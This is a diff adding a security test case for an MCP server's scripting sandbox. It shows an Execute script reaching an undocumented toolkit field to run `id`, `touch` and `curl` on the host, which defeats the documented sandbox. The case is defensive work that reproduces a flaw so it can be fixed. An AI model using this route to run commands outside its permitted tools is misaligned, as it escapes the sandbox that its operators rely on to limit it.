@@ -1,0 +1,80 @@
+# Matrix case P1013-013: Execute binds each toolkit a script names as a Jint
+# global (MCPServer.cs 286-297). A toolkit's public readonly field
+# auditEnvironment (Toolkit.cs 520-524) is reachable from the script, and
+# its public ExecuteCommandAsync(command, arguments, admin)
+# (AuditEnvironment.cs 433-449) runs any command line on the server host
+# through /bin/bash -c (LocalEnvironment.cs 75-85). The SDK reference lists
+# no such member. Here a script runs `id -u`, creates a file with touch, and
+# fetches a page from a local HTTP stand-in with curl; README.md 60-70 and
+# docs/Constraints.md 72-77 say the sandbox has no network access. The
+# container has no network (--network none), so the stand-in listens on
+# 127.0.0.1 inside it.
+case_id: P1013-013
+problem: P1013
+server: camel
+variant: camel-63f4cb2
+commit: 63f4cb2e26a2469a35f847bee607516cf6184e91
+display: side-effect
+level: mcp
+realism: possible
+realism_ko: "모델은 결과 객체와 toolkit 객체의 속성을 살펴보다가 문서에 없는 공개 필드를 쓸 수 있다. 증거 속 지시문이 그런 스크립트를 쓰게 할 수도 있다. 서버는 이 필드를 막지 않는다."
+coverage: full
+summary: >-
+  An Execute script reaches UnixToolsToolkit.auditEnvironment, a public
+  field the SDK reference does not list, and its ExecuteCommandAsync runs
+  `id -u`, creates ${DB_DIR}/escaped with touch, and fetches a page from a
+  local HTTP server with curl: any host command and network access, which
+  the project's documents say the sandbox does not allow.
+summary_ko: "`Execute` 스크립트가 문서에 없는 `UnixToolsToolkit.auditEnvironment`를 거쳐 `id`, `touch`, `curl`을 서버 호스트에서 실행했다. 문서는 네트워크 수단이 없다고 적는다."
+symptom_ko: "스크립트에서 `UnixToolsToolkit.auditEnvironment.ExecuteCommandAsync(\"id\", \"-u\", false)`를 부르자 서버 사용자의 UID가 돌아온다. 같은 방법으로 `touch`가 사건 폴더에 파일을 만들고, `curl`이 로컬 HTTP 서버의 응답을 받아 온다. 서버는 거부하지 않고 정상 실행으로 처리한다."
+expected_ko: "스크립트에는 SDK 문서에 적은 메서드만 보여야 한다. toolkit 안의 실행 환경 필드와 임의 명령 실행 메서드는 스크립트에서 닿지 않게 막아야 한다."
+impact_ko: "모델이나 증거 속 지시문이 정한 도구 밖의 명령을 서버 호스트에서 실행할 수 있다. 문서를 믿는 분석가는 서버가 네트워크로 무엇도 보내지 못한다고 잘못 안다."
+setup_ko: "분석 호스트의 127.0.0.1:18080에 작은 HTTP 서버를 띄웠다. 스크립트는 SDK에 있는 `UnixToolsToolkit`의 내부 필드로 세 명령을 실행한다."
+services:
+  - name: local_http
+    ready_port: 18080
+    # A plain HTTP server on 127.0.0.1:18080 that answers every GET with one
+    # line; it stands for any host the server's network can reach.
+    text: |
+      #!/usr/bin/env python3
+      from http.server import BaseHTTPRequestHandler, HTTPServer
+      class H(BaseHTTPRequestHandler):
+          def do_GET(self):
+              body = b"payload-from-127.0.0.1\n"
+              self.send_response(200)
+              self.send_header("Content-Type", "text/plain")
+              self.send_header("Content-Length", str(len(body)))
+              self.end_headers()
+              self.wfile.write(body)
+          def log_message(self, *a):
+              pass
+      HTTPServer(("127.0.0.1", 18080), H).serve_forever()
+steps:
+  - resource: camel://sdk/core
+    note_ko: "SDK 문서의 `UnixToolsToolkit` 항목"
+  - tool: Execute
+    note_ko: "결함 호출: toolkit 내부 필드로 임의 명령을 실행한다"
+    args:
+      script: |
+        const env = UnixToolsToolkit.auditEnvironment;
+        const a = await env.ExecuteCommandAsync("id", "-u", false);
+        log("id=" + a.Output.trim());
+        const b = await env.ExecuteCommandAsync("touch", "${DB_DIR}/escaped", false);
+        log("touch=" + b.IsCompleted);
+        const c = await env.ExecuteCommandAsync("curl", "-s http://127.0.0.1:18080/", false);
+        log("curl=" + c.Output.trim());
+expect:
+  - step: 1
+    note_ko: "SDK 문서에는 `auditEnvironment`나 `ExecuteCommandAsync`가 없다"
+    not_regex: "auditEnvironment|ExecuteCommandAsync"
+  - step: 2
+    note_ko: "서버 사용자의 UID가 돌아온다"
+    regex: "id=[0-9]+"
+  - step: 2
+    note_ko: "임의 명령이 정상 실행으로 끝난다"
+    contains: "touch=true"
+  - file_exists: "${DB_DIR}/escaped"
+    note_ko: "`touch`가 사건 폴더에 파일을 만들었다"
+  - step: 2
+    note_ko: "`curl`이 HTTP 서버의 응답을 받아 왔다"
+    contains: "curl=payload-from-127.0.0.1"
